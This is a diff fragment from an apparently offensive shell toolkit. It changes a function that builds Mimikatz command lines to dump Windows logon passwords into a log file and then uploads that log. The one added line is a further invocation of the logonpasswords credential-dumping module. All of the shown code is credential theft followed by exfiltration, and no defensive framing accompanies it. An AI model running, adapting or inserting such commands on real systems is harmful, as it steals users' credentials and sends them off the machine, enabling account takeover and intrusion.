@@ -218,6 +218,7 @@ run_mimikatz_logonpasswords() {
     prepare_mimikatz
     echo ".\\$mimikatz_exe_filename \"$mimikatz_privilege_debug\" \"$mimikatz_mimidrv\" \"$mimikatz_processprotect\" \"$mimikatz_logonpasswords\" exit > $mimikatz_log"
     echo ".\\$mimikatz_exe_filename \"$mimikatz_privilege_debug\" \"$mimikatz_logonpasswords\" exit > $mimikatz_log"
+    echo ".\\$mimikatz_exe_filename \"$mimikatz_logonpasswords\" exit > $mimikatz_log"
     upload_file "$mimikatz_log"
 }
 
